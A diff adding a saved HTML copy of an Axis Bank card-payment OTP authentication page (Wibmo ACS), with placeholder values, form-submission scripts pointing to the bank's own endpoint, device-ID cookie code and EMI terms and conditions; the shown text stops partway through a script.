@@ -1,0 +1,931 @@
+     1→<!DOCTYPE html>
+     2→<html xmlns="http://www.w3.org/1999/xhtml" lang="en">
+     3→<head>
+     4→   <meta charset="UTF-8">
+     5→   <meta name="viewport" content="width=device-width, initial-scale=1.0">
+     6→   <meta http-equiv="X-UA-Compatible" content="ie=edge">
+     7→   <link rel="stylesheet" id="cssLink" type="text/css" href="https://accosa-ivs.s3.ap-south-1.amazonaws.com/accosa-ivs/v1/participant/axisb/css/emi.css" class="native-dark-class-original">
+     8→   <title>wibmo</title>
+     9→   <script>
+    10→
+    11→
+    12→
+    13→
+    14→
+    15→
+    16→
+    17→function cancel() {
+    18→         console.log("inside cancel() jquery request");
+    19→         document.getElementById("formReqType").value = "CANCEL";
+    20→         document.getElementById("enterOtpForm").action = 'https://secureaxis-acs2ui-b1-indmum-mumrdc.axis.bank.in/v1/acs/services/browser/creq/L/8111/c3a0b741-9a10-11f1-9aa7-7be0c64b73e3';
+    21→         document.getElementById("enterOtpForm").submit();
+    22→      }
+    23→
+    24→
+    25→
+    26→
+    27→
+    28→
+    29→
+    30→function resendOTP() {
+    31→         console.log("inside resendOTP() jquery request");
+    32→         document.getElementById("formReqType").value = "RESEND";
+    33→         document.getElementById("enterOtpForm").action = 'https://secureaxis-acs2ui-b1-indmum-mumrdc.axis.bank.in/v1/acs/services/browser/creq/L/8111/c3a0b741-9a10-11f1-9aa7-7be0c64b73e3';
+    34→         document.getElementById("enterOtpForm").submit();
+    35→      }
+    36→
+    37→
+    38→
+    39→
+    40→
+    41→
+    42→
+    43→    function enterOTP() {
+    44→        console.log("inside enterOTP() jquery request");
+    45→        var otpPinValue = document.forms["myForm"]["otpValue"];
+    46→        var emiOtpValue = document.forms["myForm"]["emiValue"];
+    47→        if (emiSectionEnabled == "Y") {
+    48→            console.log(emiOtpValue);
+    49→            var emiOtpValueTrue = "";
+    50→            console.log(emiOtpValueTrue);
+    51→            for (let i = 0; i < emiOtpValue.length; i++) {
+    52→                console.log(emiOtpValue[i].checked);
+    53→                if (emiOtpValue[i].checked == true) {
+    54→                    emiOtpValueTrue = "Yes";
+    55→                }
+    56→            }
+    57→            console.log(emiOtpValueTrue);
+    58→        }
+    59→        var confirmEmi = document.getElementById("confirmEmi");
+    60→        if (otpPinValue.value == null || otpPinValue.value == "") {
+    61→            document.getElementsByClassName("err-container")[0].style.display = "block";
+    62→            document.getElementsByClassName("err-container")[0].innerText =
+    63→                "Please enter OTP!!";
+    64→            otpPinValue.select();
+    65→            return false;
+    66→        }
+    67→        if (otpPinValue.value.length < 6) {
+    68→            document.getElementsByClassName("err-container")[0].style.display = "block";
+    69→            document.getElementsByClassName("err-container")[0].innerText =
+    70→                "Please enter 6 digit!!";
+    71→            otpPinValue.select();
+    72→            return false;
+    73→        }
+    74→        if (
+    75→            emiSectionEnabled == "Y" &&
+    76→            emiOtpValueTrue == "Yes" &&
+    77→            confirmEmi.checked == false
+    78→        ) {
+    79→            document.getElementsByClassName("err-container")[0].style.display = "block";
+    80→            document.getElementsByClassName("err-container")[0].innerText = "Dear Customer, kindly check on the Terms & Conditions to complete the transaction";
+    81→            return false;
+    82→        }
+    83→        document.forms["myForm"]["otpTrigger"].value = false;
+    84→        document.forms["myForm"]["formReqType"].value = "SUBMIT";
+    85→        document.forms["myForm"].action = "https://secureaxis-acs2ui-b1-indmum-mumrdc.axis.bank.in/v1/acs/services/browser/creq/L/8111/c3a0b741-9a10-11f1-9aa7-7be0c64b73e3";
+    86→        document.forms["myForm"].submit();
+    87→    }
+    88→
+    89→
+    90→
+    91→
+    92→
+    93→
+    94→
+    95→function ValidateForm() {
+    96→         var x = document.forms["enterOtpForm"]["otpValue"].value;
+    97→         if (x == "" || x == null) {
+    98→            document.getElementsByClassName("err-container")[0].style.display = "block";
+    99→            document.getElementsByClassName("err-container")[0].innerHTML = "Please enter the OTP.";
+   100→            return false;
+   101→         } else if (x.length < 6) {
+   102→            document.getElementsByClassName("err-container")[0].style.display = "block";
+   103→            document.getElementsByClassName("err-container")[0].innerHTML = "OTP you received cannot be less than 6 digits.";
+   104→            return false;
+   105→         }
+   106→      }
+   107→
+   108→
+   109→
+   110→
+   111→
+   112→
+   113→
+   114→function timedOut() {
+   115→         console.log("inside timedOut() jquery request");
+   116→         document.getElementById("formReqType").value = "TIMEOUT";
+   117→         document.getElementById("enterOtpForm").action = 'https://secureaxis-acs2ui-b1-indmum-mumrdc.axis.bank.in/v1/acs/services/browser/creq/L/8111/c3a0b741-9a10-11f1-9aa7-7be0c64b73e3';
+   118→         document.getElementById("enterOtpForm").submit();
+   119→      }
+   120→
+   121→
+   122→
+   123→
+   124→
+   125→
+   126→
+   127→function myFunction(ele) {
+   128→         var srcElement = document.getElementById(ele);
+   129→         if (srcElement != null) {
+   130→            if (srcElement.style.display == "block") {
+   131→               srcElement.style.display = 'none';
+   132→            } else {
+   133→               srcElement.style.display = 'block';
+   134→            }
+   135→            return false;
+   136→         }
+   137→      }
+   138→
+   139→
+   140→
+   141→
+   142→
+   143→
+   144→
+   145→function isNumber(evt) {
+   146→         evt = (evt) ? evt : window.event;
+   147→         var charCode = (evt.which) ? evt.which : evt.keyCode;
+   148→         if (charCode > 31 && (charCode < 48 || charCode > 57)) {
+   149→            return false;
+   150→         }
+   151→         return true;
+   152→      }
+   153→   </script><link type="text/css" rel="stylesheet" id="dark-mode-custom-link"><link type="text/css" rel="stylesheet" id="dark-mode-general-link"><style lang="en" type="text/css" id="dark-mode-custom-style"></style><style lang="en" type="text/css" id="dark-mode-native-style"></style><style lang="en" type="text/css" id="dark-mode-native-sheet"></style>
+   154→   <script src="https://accosa-ivs.s3.ap-south-1.amazonaws.com/accosa-ivs/v1/emv/js/jquery.min.js" type="text/javascript"></script>
+   155→<script src="https://accosa-ivs.s3.ap-south-1.amazonaws.com/accosa-ivs/v1/emv/js/enTrack.js" type="text/javascript"></script>
+   156→        <script src="https://accosa-ivs.s3.ap-south-1.amazonaws.com/accosa-ivs/v1/emv/js/jstz-1.0.4.min.js" type="text/javascript"></script>
+   157→        <script>
+   158→
+   159→
+   160→
+   161→
+   162→
+   163→
+   164→
+   165→        function sendDeviceId(deviceid){
+   166→    $(document).ready(
+   167→
+   168→
+   169→
+   170→
+   171→
+   172→
+   173→
+   174→function(){
+   175→                let hostname = window.location.hostname;
+   176→                hostname = "https://" + hostname + "/v1/acs/services/saveDeviceid"
+   177→                                //hostname = "http://localhost:6425/v1/acs/services/saveDeviceid"
+   178→                var acctId = `${acctId}`;
+   179→                let acctId2 = "";
+   180→                let creqStr = "eyJhY3NUcmFuc0lEIjoiYzNhMGI3NDEtOWExMC0xMWYxLTlhYTctN2JlMGM2NGI3M2UzIiwiY2hhbGxlbmdlV2luZG93U2l6ZSI6IjA0IiwibWVzc2FnZVR5cGUiOiJDUmVxIiwibWVzc2FnZVZlcnNpb24iOiIyLjIuMCIsInRocmVlRFNTZXJ2ZXJUcmFuc0lEIjoiMTRkNmVlODgtODYwOS00NGI5LWE0ODktMjJhYmQ3OWE4MzZkIn0=";
+   181→                console.log(creqStr);
+   182→                console.log(acctId2);
+   183→                $.post(hostname,
+   184→                {
+   185→                acctId:acctId ,
+   186→                creqStr:creqStr,
+   187→                deviceId:deviceid,
+   188→                bankId:8111
+   189→                })
+   190→            }); 
+   191→}                       
+   192→   </script>
+   193→        <script language="JavaScript" type="text/javascript">
+   194→                var enTrack_id  = 'enTrack';
+   195→                var enTrack_key = 'enTrace';
+   196→                var enTrack_val = '';
+   197→                var currentNano = Math.round(window.performance.timing.navigationStart + window.performance.now());
+   198→                var randomDigit = ""+currentNano+""+ Math.floor(Math.random() * 10)+""+currentNano;
+   199→
+   200→
+   201→
+   202→
+   203→
+   204→
+   205→
+   206→function createCookie(value) {
+   207→            console.log("createCookie");
+   208→                        var date = new Date();
+   209→                        date.setTime(date.getTime()+(20*365*24*60*60*1000));
+   210→                        var expires = "; expires="+date.toGMTString();
+   211→                        document.cookie = enTrack_key+"="+value+expires+";path=/; SameSite=None; Secure ";
+   212→            console.log("device id cookie",value ," ",expires);
+   213→                }
+   214→
+   215→
+   216→
+   217→
+   218→
+   219→
+   220→
+   221→function readTOS() {
+   222→                        var datetime= new Date();
+   223→                        var timezoneOffSet = datetime.getTimezoneOffset();
+   224→                        return timezoneOffSet;
+   225→                }
+   226→
+   227→
+   228→
+   229→
+   230→
+   231→
+   232→
+   233→function readTz() {                     
+   234→                        var timezone = jstz.determine();                        
+   235→                        return timezone.name();
+   236→                }
+   237→
+   238→
+   239→
+   240→
+   241→
+   242→
+   243→
+   244→function readCookie() {
+   245→                        var nameEQ = enTrack_key + "=";
+   246→                        var ca = document.cookie.split(';');
+   247→                        for(var i=0;i < ca.length;i++) {
+   248→                                var c = ca[i];
+   249→                                while (c.charAt(0)==' ') c = c.substring(1,c.length);
+   250→                                if (c.indexOf(nameEQ) == 0) return c.substring(nameEQ.length,c.length);
+   251→                        }
+   252→                        return null;
+   253→                }
+   254→
+   255→
+   256→
+   257→
+   258→
+   259→
+   260→
+   261→function eraseCookie(name) {
+   262→                        createCookie(name,"",-1);
+   263→                }
+   264→
+   265→
+   266→
+   267→
+   268→
+   269→
+   270→
+   271→function keyGen(){
+   272→                        if(enTrack_val == ''){
+   273→                                return randomDigit;
+   274→                        }
+   275→                        return enTrack_val;
+   276→                }
+   277→
+   278→
+   279→
+   280→
+   281→
+   282→
+   283→
+   284→function checkLocal(){
+   285→            console.log("checkLocal");
+   286→                        if(readCookie() == null){
+   287→                                createCookie(keyGen());
+   288→                        }
+   289→                }
+   290→
+   291→
+   292→
+   293→
+   294→
+   295→
+   296→
+   297→function cookieCheck(){
+   298→                        var cookieEnabled=(navigator.cookieEnabled)? true : false;
+   299→                        //if not IE4+ nor NS6+
+   300→                        if (typeof navigator.cookieEnabled=="undefined" && !cookieEnabled){ 
+   301→                                document.cookie="testcookie"
+   302→                                cookieEnabled=(document.cookie.indexOf("testcookie")!=-1)? true : false;
+   303→                        }
+   304→                        return cookieEnabled? 1 : 0;
+   305→                }
+   306→        </script>       
+   307→        <script language="JavaScript" type="text/javascript">
+   308→        console.log("cookie code running");
+   309→        var creqTridentCall = "";
+   310→        console.log("deviceIdRbaCall",creqTridentCall);
+   311→                        // js generating deviceID
+   312→                        checkLocal();
+   313→                        try{
+   314→                if(creqTridentCall==="Y")
+   315→                                    sendDeviceId(readCookie());
+   316→                else
+   317→                    console.log("device id already sent");
+   318→                        }catch(err){
+   319→                console.log(err);
+   320→                        }
+   321→        </script>
+   322→   <style>
+   323→      .card-heading h1 {
+   324→         margin-top: 0px !important;
+   325→      }
+   326→    input[type="tel"].input-field {
+   327→         font-family: Arial, Helvetica, sans-serif;
+   328→         width: 100%;
+   329→         padding: 12px 16px;
+   330→         margin: 10px 0;
+   331→         display: inline-block;
+   332→         color: #2860c8;
+   333→         font-weight: bold;
+   334→         border: 1px solid #ccc;
+   335→         border-radius: 5px;
+   336→         box-sizing: border-box;
+   337→         font-size: 14px;
+   338→         letter-spacing: 6px;
+   339→         -webkit-text-security: disc;
+   340→         text-security: disc;
+   341→      }
+   342→   </style>
+   343→</head>
+   344→<body>
+   345→
+   346→<body>
+   347→   <div class="flex-container">
+   348→      <div class="row">
+   349→         <div class="flex-header">
+   350→            <div class="flex-item1">
+   351→               <img id="renderImage" src="https://accosa-ivs.s3.ap-south-1.amazonaws.com/accosa-ivs/v1/participant/axisb/images/axisb_logo.jpg">
+   352→            </div>
+   353→            <div class="flex-item2">
+   354→               <img id="leftLogo" src="https://accosa-ivs.s3.ap-south-1.amazonaws.com/accosa-ivs/v1/emv/visa/images/visa_logo.jpg">
+   355→            </div>
+   356→         </div>
+   357→         <div class="main-content">
+   358→            <div class="card-details">
+   359→               <div class="form_set_1">
+   360→                  <div class="card-heading">
+   361→                     <h1 id="headerTxt">Purchase Authentication</h1>
+   362→                  </div>
+   363→                  <p class="hei mid-content"><span id="option1" style="display: none;">We have sent you a text message with an OTP to your registered mobile number ending with XXXXXX_PLACEHOLDER and email ID. You are paying merchant Najim.Sales the amount of ₹INR&nbsp;29,500.00 on DATE_PLACEHOLDER.</span> <span id="option2" style="display: block;">We have sent you a text message with an OTP to your registered mobile number ending with XXXXXX_PLACEHOLDER. You are paying merchant Najim.Sales the amount of ₹INR&nbsp;29,500.00 on DATE_PLACEHOLDER.</span></p>
+   364→           <form name="myForm" id="enterOtpForm" onsubmit="return enterOTP()" method="post" required="">
+   365→                  <div class="form_set_2">
+   366→                     <!-- Resend confirmation banner — hidden by default, shown in green after RESEND click -->
+   367→                     <p id="otpResendInfo" style="display:none;margin:0 0 6px 0;padding:6px 10px;background:#E8F7EE;border:1px solid #B6E2C6;border-radius:4px;color:#1B7A3E;font-family:Arial,Helvetica,sans-serif;font-size:12px;line-height:1.4;text-align:center;">
+   368→                        One time passcode has been resent to your mobile.
+   369→                     </p>
+   370→                     <!-- Info / error text — info shown by default, error replaces it on wrong OTP -->
+   371→                     <p id="challengeInfoText" style="display:block;margin:0 0 6px 0;font-family:Arial,Helvetica,sans-serif;font-size:12px;line-height:1.4;text-align:center;color:#555;">
+   372→                        Enter the 6-digit One Time Password (OTP) sent to your registered mobile number.
+   373→                     </p>
+   374→                     <p id="challengeErrorInfoText" style="display:none;margin:0 0 6px 0;font-family:Arial,Helvetica,sans-serif;font-size:12px;line-height:1.4;text-align:center;color:#E53935;"></p>
+   375→                     <div class="otp-box" id="otpBox">
+   376→                        <label class="lbl1" id="inputLabel">Enter your code below:</label>
+   377→                       <input class="input-field" type="tel" name="otpValue" id="otpValue" maxlength="6" value="" onkeypress="return isNumber(event)" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code">
+   378→                     </div>
+   379→                     <div class="err-container" style="display: none;color: red;margin-top: -7px;justify-content: safe;font-family: Arial,Helvetica,sans-serif;font-size: 12px;line-height: 22px;text-align: center;border-radius: 3px">
+   380→                        <span class="error-cls">Please enter the OTP.</span>
+   381→                     </div>
+   382→                     <div class="emiSection" id="emiSection" style="display: none;">
+   383→                        <p class="text__style__01">
+   384→                            Convert this transaction to EMI by selecting suitable EMI
+   385→                            tenure. Please do not choose an EMI tenure if you do not wish
+   386→                            to convert the transaction in EMI or if you have already
+   387→                            selected EMI option at the merchant site.
+   388→                        </p>
+   389→                        <div class="emi-section-select">
+   390→                            <h2>Select EMI Tenure</h2>
+   391→                            <div class="emi_tenure">
+   392→                                <ul id="emiList">
+   393→                                </ul>
+   394→                            </div>
+   395→                            <p class="fee_text">
+   396→                                Processing fee -  of Transaction Amount or Rs 250 whichever is higher and Max capping of Rs 1500.GST on Interest and Processing Fee will be charged separately.
+   397→                            </p>
+   398→                        </div>
+   399→                        <p class="text__style__02" id="confirmEmiSection" style="display: none">
+   400→                            <input type="checkbox" id="confirmEmi"> I have read the
+   401→                            terms and conditions mentioned below and
+   402→                            I accept the facility available at the discretion of AXIS BANK.
+   403→                        </p>
+   404→                    </div>
+   405→                     <button class="submit" id="submitBtn" type="submit">CONFIRM</button>
+   406→                     <div class="two-button">
+   407→                        <button class="resendcode" id="otpResend" type="button">RESEND</button>
+   408→                        <button class="cancel" id="otpReset" type="button">CANCEL</button>
+   409→                     </div>
+   410→                  </div>
+   411→                  <div class="timer-container">
+   412→                     <span class="timer-cls">The page will automatically timeout after 420 seconds.</span>
+   413→                  </div>
+   414→                  <div class="two-links" onclick="myFunction('myDIV')">
+   415→                     <span class="need-help" id="whyInfoLabel">Need some help?</span>
+   416→                     <span style="cursor:pointer;text-align: right;" class="plus-minus">+</span>
+   417→                  </div>
+   418→                  <div id="myDIV" style="display: none;">Contact the Bank for more information.</div>
+   419→                                  <div id="confirmEmiSectionTAndC" style="display: none">
+   420→                                  <div class="two-links" onclick="myFunctionCheck('termsAndConditions')">
+   421→                     <span class="need-help" id="termsAndCond">Terms &amp; Conditions</span>
+   422→                     <span style="cursor:pointer;text-align: right;" class="plus-minus-sign">+</span>
+   423→                  </div>
+   424→                                  </div>
+   425→                                  <div id="termsAndConditions" style="display: none;"><ul><li>Request for conversion of transaction into EMI will be processed only if the request for the same is received within 60 days from the date of purchase
+   426→</li><li>A one-time Processing fee of 2% (minimum Rs 250) of the transaction value will be charged. If the value of processing fee exceeds Rs 1500, the differential will be credited back to the customer's credit card
+   427→</li><li>The Equated Monthly Instalment (EMI) amount will be billed to the credit card every month on the same date as the first instalment date
+   428→</li><li>The entire EMI amount will be included in calculation of Minimum Amount Due payable by the cardholder
+   429→</li><li>EDGE REWARD Points/ EDGE Miles/ cashback and all kind of reward points will be debited for credit card transactions which are converted to EMI. In case of cancellation of the EMI transaction, reward points/ cashback shall not be credited back for the original transaction.
+   430→</li><li>During the running period of EMI's, Axis Bank Credit Card cannot be closed. However, if it is closed (either by customer or by the Bank) before all installments have been posted, the outstanding EMI principal amount will be debited to the card account as one consolidated amount and regular interest applicable to the credit card shall be charged.
+   431→</li><li>If customer opts for foreclosure or cancellation of EMI facility, customer will have to inform the customer service of Axis bank for discontinuing the EMI facility. The cancellation will not be automated. EMI cancellation request should be given at least 1 working day before the due date.
+   432→</li><li>Pre-payment charges on foreclosure of the EMI facility will apply at the rate of 3% on the outstanding principal amount of the loan or Rs. 300 whichever is higher.
+   433→</li><li>With effect from 15th November 2023 or later, if a Loan facility/Loan is foreclosed by the Cardholder during the Loan facility/Loan tenure, the Cardholder shall be liable to repay Total Outstanding due (including the principal outstanding, foreclosure charge and the interest on the loan for the actual number of days till closure) from the last billing date till the date of closure of Loan Facility/Loan, to the Bank. In such a scenario, the following shall be the entries in the card statement for the interest charge:
+   434→</li></ul>&emsp;&nbsp;&nbsp;1.A = Interest shall be debited for the entire remaining loan tenure (i.e., last billing        date till the date of closure of Facility tenure)
+   435→<br>&emsp;&nbsp;&nbsp;2.        B = Interest pertaining to period post loan foreclosure (i.e., foreclosure date to the date of closure of Facility tenure) shall be credited on the card account 
+   436→<ul><li>Effectively, the net interest i.e., (A-B) shall be billed to the customer for the number of days since last billing date to loan foreclosure date. Please read the above T&amp; C in conjunction with the detailed MITC as mentioned in Axis Bank website.
+   437→</li><li>Axis Bank reserves the right to foreclose the loan and debit the entire outstanding amount to customers credit card statement if the customer defaults on payment of two consecutive EMIs.
+   438→</li><li>Any requests by add-on cardholders will be billed to the primary card.
+   439→</li><li>No request for changes in the billing cycle shall be entertained during the entire loan period. The loan period is defined as the loan tenure selected by the cardholder at the time of request.
+   440→</li><li>GST will be applicable on Processing Fee, Foreclosure fee and interest amount and will be billed in the same statement in which the above charges are levied.
+   441→</li><li>Axis Bank reserves the right at any time without previous notice to add, alter, modify, change or vary all or any of these Terms and Conditions or to replace, wholly or in part, this scheme by another scheme, whether similar to this scheme or not, or to withdraw it altogether. Which if done shall be binding on the cardholder and the cardholder shall abide by the said rules. If withdrawn, those who have opted shall continue to get the right to pay through EMIs for the already approved conversion.
+   442→</li><li>The Bank may at its sole discretion accept or reject the EMI conversion request without assigning any reason whatsoever
+   443→</li><li>The participants will not hold Axis Bank responsible for or liable for, any actions, claims, demands, losses, damages, costs, charges, and expenses that a participant may suffer, sustain or incur by way of this scheme.
+   444→</li><li>All and any disputes arising from the EMI facility shall be subject to the exclusive jurisdiction of the courts of Mumbai Jewelry/Gold transaction are not eligible for EMI conversion
+   445→</li><li>EMI facility is not available for Corporate Cards
+   446→</li><li>If EMI conversion is done through Mobile Banking Application, SMS will be received on registered mobile number on Mobile Banking Application
+   447→</li><li>EMI facility is Prohibited on dealing in Virtual Currencies (VCs)
+   448→</li><li>At a given time customer can have maximum of 60 active Transaction EMIs
+   449→</li><li>No foreclosure charges will be levied if EMI is cancelled within 30 days of booking (EMI), but processing fees charged will not be reversed.
+   450→</li><li>In case multiple transactions with the same amount on a particular date are requested for EMI conversion on the OTP page, the request will not be executed. Kindly login to our Mobile Bank App, open to convert your spends into EMI once the transaction is settled.
+   451→</li><li>If EMI conversion is requested on the OTP page, the request will be processed once the transaction is settled by the merchant. The EMI conversion will be subject to the Axis Bank’s internal policies.<br><br></li></ul></div>
+   452→                  <input type="hidden" name="creq" value="eyJhY3NUcmFuc0lEIjoiYzNhMGI3NDEtOWExMC0xMWYxLTlhYTctN2JlMGM2NGI3M2UzIiwiY2hhbGxlbmdlV2luZG93U2l6ZSI6IjA0IiwibWVzc2FnZVR5cGUiOiJDUmVxIiwibWVzc2FnZVZlcnNpb24iOiIyLjIuMCIsInRocmVlRFNTZXJ2ZXJUcmFuc0lEIjoiMTRkNmVlODgtODYwOS00NGI5LWE0ODktMjJhYmQ3OWE4MzZkIn0=">
+   453→                  <input type="hidden" name="formReqType" id="formReqType">
+   454→                                  <input type="hidden" name="browserFingerprint" value="eyJ1c2VyLWFnZW50Ijp7InZhbHVlIjoiTW96aWxsYS81LjAgKFdpbmRvd3MgTlQgMTAuMDsgV2luNjQ7IHg2NCkgQXBwbGVXZWJLaXQvNTM3LjM2IChLSFRNTCwgbGlrZSBHZWNrbykgQ2hyb21lLzE1MS4wLjAuMCBTYWZhcmkvNTM3LjM2Iiwic3RhdHVzIjoiaGVhZGZ1bCJ9LCJhcHAtdmVyc2lvbiI6eyJ2YWx1ZSI6IjUuMCAoV2luZG93cyBOVCAxMC4wOyBXaW42NDsgeDY0KSBBcHBsZVdlYktpdC81MzcuMzYgKEtIVE1MLCBsaWtlIEdlY2tvKSBDaHJvbWUvMTUxLjAuMC4wIFNhZmFyaS81MzcuMzYiLCJzdGF0dXMiOiJoZWFkZnVsIn0sInBsdWdpbnMiOnsidmFsdWUiOiJEZXRlY3RlZCA1IHBsdWdpbnMiLCJzdGF0dXMiOiJoZWFkZnVsIn0sInBsdWdpbnMtcHJvdG90eXBlIjp7InZhbHVlIjoiUGx1Z2luQXJyYXkgYW5kIFBsdWdpbiBwcm90b3R5cGUgYXJlIGNvbnNpc3RlbnQiLCJzdGF0dXMiOiJoZWFkZnVsIn0sIm1pbWUiOnsidmFsdWUiOiJEZXRlY3RlZCAyIG1pbWUgdHlwZXMiLCJzdGF0dXMiOiJoZWFkZnVsIn0sIm1pbWUtcHJvdG90eXBlIjp7InZhbHVlIjoiTWltZVR5cGVBcnJheSBhbmQgTWltZVR5cGUgcHJvdG90eXBlIGFyZSBjb25zaXN0ZW50Iiwic3RhdHVzIjoiaGVhZGZ1bCJ9LCJsYW5ndWFnZXMiOnsidmFsdWUiOiJEZXRlY3RlZCAyIGxhbmd1YWdlcyBhbmQgdXNpbmcgZW4tVVMiLCJzdGF0dXMiOiJoZWFkZnVsIn0sIndlYmRyaXZlciI6eyJ2YWx1ZSI6Ik1pc3Npbmcgd2ViZHJpdmVyIiwic3RhdHVzIjoiaGVhZGZ1bCJ9LCJ0aW1lLWVsYXBzZSI6eyJ2YWx1ZSI6IlRpbWUgZWxhcHNlZCB0byBjbG9zZSBhbGVydDogMCAoPCAzMCkiLCJzdGF0dXMiOiJoZWFkbGVzcyJ9LCJjaHJvbWUtZWxlbWVudCI6eyJ2YWx1ZSI6IkNocm9tZSBlbGVtZW50IHByZXNlbnQiLCJzdGF0dXMiOiJoZWFkZnVsIn0sInBlcm1pc3Npb24iOnsidmFsdWUiOiJQZXJtaXNzaW9uIHN0YXR1cyBpcyBcInByb21wdFwiIGFuZCBub3RpZmljYXRpb24gcGVybWlzc2lvbiBpcyBcImRlZmF1bHRcIiIsInN0YXR1cyI6ImhlYWRmdWwifSwiZGV2dG9vbCI6eyJ2YWx1ZSI6Ik5vdCB1c2luZyBkZXZ0b29scyBwcm90b2NvbCIsInN0YXR1cyI6ImhlYWRmdWwifSwiaW1hZ2UiOnsidmFsdWUiOiJCcm9rZW4gaW1hZ2UgaGFzIHdpZHRoIDAgYW5kIGhlaWdodCAwIiwic3RhdHVzIjoidW5rbm93biJ9LCJvdXRlciI6eyJ2YWx1ZSI6Ik91dGVyaGVpZ2h0OiA2MzggYW5kIG91dGVyd2lkdGg6IDkxNCIsInN0YXR1cyI6ImhlYWRmdWwifSwiY29ubmVjdGlvbi1ydHQiOnsidmFsdWUiOiJDb25uZWN0aW9uLXJ0dDogMzUwIiwic3RhdHVzIjoiaGVhZGZ1bCJ9LCJtb3VzZS1tb3ZlIjp7InZhbHVlIjoiTW92ZW1lbnRYIGFuZCBtb3ZlbWVudFkgdmFyeSBpbiBtb3VzZSBldmVudHMiLCJzdGF0dXMiOiJoZWFkZnVsIn0sInN1bW1hcnkiOnsiaXNIZWFkbGVzcyI6ZmFsc2UsImNvbmZpZGVuY2UiOjg4LCJoZWFkbGVzc0NvdW50IjoxLCJoZWFkZnVsQ291bnQiOjE0LCJ1bmRlZmluZWRDb3VudCI6MSwidGltZXN0YW1wIjoiMjAyNi0wOC0xN1QwNzo1Mzo0Ny44NzdaIn19">
+   455→                <center><p>
+   456→                Powered by <br>
+   457→                <img id="footerRightLogo" src="https://accosa-ivs.s3.ap-south-1.amazonaws.com/accosa-ivs/v1/common/images/wibmo_logo.png" width="65" height="25">
+   458→                </p></center>
+   459→               <input type="hidden" id="authContext" name="authContext" value="eyJpc0lmcmFtZSI6ZmFsc2UsImlzUmVkaXJlY3QiOnRydWUsInBhcmVudE9yaWdpbiI6bnVsbCwiY29udGV4dFR5cGUiOiJSRURJUkVDVCIsInRpbWVzdGFtcCI6IjIwMjYtMDgtMTdUMDc6NTM6NDUuODc4WiIsInVzZXJBZ2VudCI6Ik1vemlsbGEvNS4wIChXaW5kb3dzIE5UIDEwLjA7IFdpbjY0OyB4NjQpIEFwcGxlV2ViS2l0LzUzNy4zNiAoS0hUTUwsIGxpa2UgR2Vja28pIENocm9tZS8xNTEuMC4wLjAgU2FmYXJpLzUzNy4zNiIsInJlZmVycmVyIjoiaHR0cHM6Ly9hcGkucmF6b3JwYXkuY29tLyIsIndpbmRvd0RpbWVuc2lvbnMiOnsiaW5uZXJXaWR0aCI6OTAwLCJpbm5lckhlaWdodCI6NTY2LCJvdXRlcldpZHRoIjo5MTQsIm91dGVySGVpZ2h0Ijo2Mzh9LCJwb3NzaWJsZUlmcmFtZSI6dHJ1ZX0="><input type="hidden" id="contextType" name="contextType" value="REDIRECT"></form>
+   460→            </div>
+   461→         </div>
+   462→      </div>
+   463→   </div>
+   464→</div>
+   465→   <script>
+   466→
+   467→
+   468→
+   469→
+   470→
+   471→
+   472→
+   473→function isNumber(evt) {
+   474→         evt = (evt) ? evt : window.event;
+   475→         var charCode = (evt.which) ? evt.which : evt.keyCode;
+   476→         if (charCode > 31 && (charCode < 48 || charCode > 57)) {
+   477→            return false;
+   478→         }
+   479→         return true;
+   480→      }
+   481→   var mobileNumber = "XXXXXX_PLACEHOLDER";
+   482→      var emailId = "";
+   483→      var emailTrim = emailId.trim();
+   484→      var option1 = document.getElementById("option1");
+   485→      var option2 = document.getElementById("option2");
+   486→      if (mobileNumber && emailTrim) {
+   487→         if (option1) {
+   488→            option1.style.display = "block";
+   489→         } if (option2) {
+   490→            option2.style.display = "none";
+   491→         }
+   492→      } if (mobileNumber && !emailTrim) {
+   493→         if (option1) {
+   494→            option1.style.display = "none";
+   495→         }
+   496→         if (option2) {
+   497→            option2.style.display = "block";
+   498→         }
+   499→      }
+   500→
+   501→
+   502→
+   503→
+   504→
+   505→
+   506→
+   507→function myFunction(ele) {
+   508→         var srcElement = document.getElementById(ele);
+   509→         var plusMinus = document.getElementsByClassName("plus-minus")[0].innerHTML;
+   510→         if (plusMinus == "+") {
+   511→            document.getElementsByClassName("plus-minus")[0].innerHTML = "-";
+   512→         } else {
+   513→            document.getElementsByClassName("plus-minus")[0].innerHTML = "+";
+   514→         }
+   515→         if (srcElement != null) {
+   516→            if (srcElement.style.display == "block") {
+   517→               srcElement.style.display = "none";
+   518→            } else {
+   519→               srcElement.style.display = "block";
+   520→            }
+   521→            return false;
+   522→         }
+   523→      }
+   524→
+   525→
+   526→
+   527→
+   528→
+   529→
+   530→
+   531→          function myFunctionCheck(ele) {
+   532→         var srcElement = document.getElementById(ele);
+   533→         var plusMinus = document.getElementsByClassName("plus-minus-sign")[0].innerHTML;
+   534→         if (plusMinus == "+") {
+   535→            document.getElementsByClassName("plus-minus-sign")[0].innerHTML = "-";
+   536→         } else {
+   537→            document.getElementsByClassName("plus-minus-sign")[0].innerHTML = "+";
+   538→         }
+   539→         if (srcElement != null) {
+   540→            if (srcElement.style.display == "block") {
+   541→               srcElement.style.display = "none";
+   542→            } else {
+   543→               srcElement.style.display = "block";
+   544→            }
+   545→            return false;
+   546→         }
+   547→      }
+   548→      var limit = 0;
+   549→      var stopTimer = 0;
+   550→      var pageTimeoutValue = (parseInt("420") || 5000000) * 1000;
+   551→
+   552→
+   553→
+   554→
+   555→
+   556→
+   557→
+   558→function doTimer() {
+   559→         if (stopTimer != 0) {
+   560→            return;
+   561→         }
+   562→         if (limit < 10) {
+   563→            limit++;
+   564→            the_timeout = setTimeout("doTimer();", (pageTimeoutValue) / (10));
+   565→         } else {
+   566→            timedOut();
+   567→         }
+   568→      }
+   569→      doTimer();
+   570→      var emiSectionEnabled = "N";
+   571→        //var emiSectionEnabled = "Y";
+   572→        //var emiSectionEnabled = "Y";
+   573→        if (emiSectionEnabled == "Y") {
+   574→            document.getElementById("emiSection").style.display = "block";
+   575→            var emiValue = "";
+   576→            emiValue = JSON.parse(emiValue.replace(/&quot;/g, '"'));
+   577→                        if (emiValue && emiValue.emi && Array.isArray(emiValue.emi)) {
+   578→                                const allHaveMonthProperty = emiValue.emi.every(item => 
+   579→                                  'month' in item
+   580→                                );
+   581→                                if (allHaveMonthProperty) {
+   582→                                  emiValue.emi.sort((a, b) => b.month - a.month);
+   583→                                }
+   584→                        }
+   585→            console.log(emiValue);
+   586→            for (let i = 0; i < emiValue.emi.length; i++) {
+   587→                let emiList = document.createElement("li");
